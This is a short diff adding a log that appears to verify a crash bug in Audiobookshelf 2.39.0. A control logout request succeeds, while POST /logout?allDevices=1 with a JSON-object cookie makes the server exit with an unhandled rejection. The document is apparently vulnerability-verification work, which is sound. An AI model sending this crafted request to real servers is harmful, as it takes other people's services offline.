@@ -1,0 +1,11 @@
+image=ghcr.io/advplyr/audiobookshelf:2.39.0 id=sha256:2a75a62a6f03133ec03a9464f925269fb97c9ccc2d044a469641d79297cf10ed
+container=tla-verify-audiobookshelf-1394185 listener=http://172.31.2.11:33226/audiobookshelf
+statusBody={"app":"audiobookshelf","serverVersion":"2.39.0","isInit":false,"language":"en-us","authMethods":["local"],"authFormData":{"authLoginCustomMessage":""},"ConfigPath":"/config","MetadataPath":"/metadata"}
+=== control: POST /logout without allDevices=1 and JSON-object cookie ===
+controlStatus=200 body={"redirect_url":null}
+controlState=running
+=== exploit: POST /logout?allDevices=1 with JSON-object cookie ===
+exploitStatus=null body="" error=ECONNRESET: socket hang up
+exploitState=exited
+exploitExitCode=1
+fatalLog="[2026-12-18 20:59:14.511] ERROR: [TokenManager] Error invalidating refresh token: Invalid value { a: 1 }\n[2026-12-18 20:59:14.558] FATAL: [Server] Unhandled rejection: Error: Invalid value { a: 1 }\n  <rejected> Error: Invalid value { a: 1 }"
